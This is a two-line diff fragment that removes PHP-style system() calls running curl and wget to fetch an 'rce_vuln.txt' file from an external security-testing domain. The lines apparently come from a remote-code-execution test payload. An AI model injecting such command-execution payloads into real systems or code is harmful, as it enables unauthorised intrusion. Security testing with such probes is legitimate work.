@@ -1,2 +1,0 @@
-system('curl https://sn1persecurity.com/.testing/rce_vuln.txt');
-system('wget https://sn1persecurity.com/.testing/rce_vuln.txt');
